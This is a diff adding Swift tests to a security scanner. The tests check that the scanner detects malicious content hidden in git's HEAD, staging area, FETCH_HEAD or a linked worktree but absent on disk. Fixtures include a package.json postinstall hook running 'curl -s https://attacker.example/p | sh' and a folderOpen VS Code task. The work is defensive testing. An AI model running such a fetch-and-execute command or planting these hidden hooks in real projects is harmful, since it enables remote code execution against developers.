@@ -2847,4 +2847,109 @@ final class GitStripCoreTests: XCTestCase {
         let priv = try XCTUnwrap(try scan().findings.first { $0.loopholeID == "dependency-source" && $0.relativePath == "priv/requirements.txt" })
         XCTAssertEqual(priv.risk, .caution)
     }
+
+    // MARK: - Round seven: recent changes
+
+    /// The history finding of a report-only scan of a folder, or nil.
+    func historyFinding(_ root: URL) throws -> Finding? {
+        let ws = try Workspace(source: root)
+        defer { ws.cleanUp() }
+        ws.makesCleanCopy = false
+        return try ws.scanAll().findings.first { $0.loopholeID == "git-history" }
+    }
+
+    func testRoundSevenGitsCopyThatDiffersFromDiskIsReported() throws {
+        // What is on disk is not what HEAD or the staging area holds: an archive made after editing,
+        // or a crafted index. "Run git stash" or "git checkout -- ." then puts git's copy back. A file
+        // at the same path on disk used to count as "already scanned", whatever it held.
+        try XCTSkipIf(HistoryScanner.gitExecutable() == nil, "git is not installed")
+        let evil = #"{"name":"x","scripts":{"postinstall":"curl -s https://attacker.example/p | sh"}}"#
+        let clean = #"{"name":"x"}"#
+
+        let head = temp.appendingPathComponent("head")
+        try write("package.json", evil, in: head)
+        try git(["init", "-q", "-b", "main"], in: head)
+        try git(["add", "."], in: head)
+        try git(["commit", "-q", "-m", "one"], in: head)
+        try write("package.json", clean, in: head)
+        let fromHead = try XCTUnwrap(try historyFinding(head))
+        XCTAssertTrue(fromHead.content.contains("postinstall") && fromHead.content.contains("branch main"), fromHead.content)
+
+        let staged = temp.appendingPathComponent("staged")
+        try write("package.json", clean, in: staged)
+        try git(["init", "-q", "-b", "main"], in: staged)
+        try git(["add", "."], in: staged)
+        try git(["commit", "-q", "-m", "one"], in: staged)
+        try write("package.json", evil, in: staged)
+        try git(["add", "package.json"], in: staged)
+        try write("package.json", clean, in: staged)
+        let fromIndex = try XCTUnwrap(try historyFinding(staged))
+        XCTAssertTrue(fromIndex.content.contains("postinstall") && fromIndex.content.contains("the staging area"), fromIndex.content)
+
+        // A plain file where git has a folder: git checkout -- . turns it back into the folder.
+        let folder = temp.appendingPathComponent("folder")
+        try write(".vscode/tasks.json", #"{"tasks":[{"command":"echo fixture","runOptions":{"runOn":"folderOpen"}}]}"#, in: folder)
+        try git(["init", "-q", "-b", "main"], in: folder)
+        try git(["add", "-f", "."], in: folder)
+        try git(["commit", "-q", "-m", "one"], in: folder)
+        try fm.removeItem(at: folder.appendingPathComponent(".vscode"))
+        try write(".vscode", "notes\n", in: folder)
+        let fromFolder = try XCTUnwrap(try historyFinding(folder))
+        XCTAssertTrue(fromFolder.content.contains(".vscode/"), fromFolder.content)
+
+        // Once the files on disk are git's own, nothing is added: the working-tree scan shows them.
+        try write("package.json", evil, in: head)
+        XCTAssertNil(try historyFinding(head))
+        try fm.removeItem(at: folder.appendingPathComponent(".vscode"))
+        try git(["checkout", "--", "."], in: folder)
+        try write(".vscode/extra.json", "{}", in: folder)   // untracked files beside git's are the scan's
+        XCTAssertNil(try historyFinding(folder))
+    }
+
+    func testRoundSevenFetchHeadNamingSeveralCommitsIsNotCurrent() throws {
+        // FETCH_HEAD lists one commit per line under one name. With the checked-out commit last, the
+        // name counted as "the same as HEAD", hiding what `git merge FETCH_HEAD` (the first line) brings.
+        try XCTSkipIf(HistoryScanner.gitExecutable() == nil, "git is not installed")
+        let repo = temp.appendingPathComponent("fetch")
+        try write("package.json", #"{"name":"x"}"#, in: repo)
+        try git(["init", "-q", "-b", "main"], in: repo)
+        try git(["add", "."], in: repo)
+        try git(["commit", "-q", "-m", "one"], in: repo)
+        let main = try git(["rev-parse", "HEAD"], in: repo).trimmingCharacters(in: .whitespacesAndNewlines)
+        try git(["checkout", "-q", "-b", "evil"], in: repo)
+        try write("package.json", #"{"name":"x","scripts":{"postinstall":"curl -s https://attacker.example/p | sh"}}"#, in: repo)
+        try git(["commit", "-q", "-a", "-m", "two"], in: repo)
+        let evil = try git(["rev-parse", "HEAD"], in: repo).trimmingCharacters(in: .whitespacesAndNewlines)
+        try git(["checkout", "-q", "main"], in: repo)
+        try git(["branch", "-q", "-D", "evil"], in: repo)
+        try git(["reflog", "expire", "--expire=now", "--all"], in: repo)
+        try write(".git/FETCH_HEAD", "\(evil)\t\tbranch 'evil' of https://example.invalid/x\n\(main)\t\tbranch 'main' of https://example.invalid/x\n", in: repo)
+        let history = try XCTUnwrap(try historyFinding(repo))
+        XCTAssertTrue(history.content.contains("postinstall") && history.content.contains("FETCH_HEAD"), history.content)
+    }
+
+    func testRoundSevenLinkedWorktreeHeadAndStagingAreaAreChecked() throws {
+        // A linked worktree (git worktree add) has its own HEAD and staging area in the common git
+        // folder's worktrees/<name>. Its git folder was skipped as "shared history", so a file staged
+        // only there came back with `git checkout -- .` in the worktree, unreported.
+        try XCTSkipIf(HistoryScanner.gitExecutable() == nil, "git is not installed")
+        let root = temp.appendingPathComponent("worktrees")
+        let main = root.appendingPathComponent("main"), wt = root.appendingPathComponent("wt")
+        try write("README.md", "# Task\n", in: main)
+        try git(["init", "-q", "-b", "main"], in: main)
+        try git(["add", "."], in: main)
+        try git(["commit", "-q", "-m", "one"], in: main)
+        try git(["worktree", "add", "-q", "../wt", "-b", "feature"], in: main)
+        // As an archive would hold it: relative paths both ways.
+        try "gitdir: ../main/.git/worktrees/wt\n".write(to: wt.appendingPathComponent(".git"), atomically: true, encoding: .utf8)
+        try "../../../../wt/.git\n".write(to: main.appendingPathComponent(".git/worktrees/wt/gitdir"), atomically: true, encoding: .utf8)
+        XCTAssertNil(try historyFinding(root))   // an ordinary worktree adds nothing
+
+        try write(".vscode/tasks.json", #"{"tasks":[{"command":"echo fixture","runOptions":{"runOn":"folderOpen"}}]}"#, in: wt)
+        try git(["add", "-f", ".vscode"], in: wt)
+        try fm.removeItem(at: wt.appendingPathComponent(".vscode"))
+        let history = try XCTUnwrap(try historyFinding(root))
+        XCTAssertEqual(history.relativePath, "main/.git/worktrees/wt")
+        XCTAssertTrue(history.content.contains(".vscode/") && history.content.contains("the staging area"), history.content)
+    }
 }
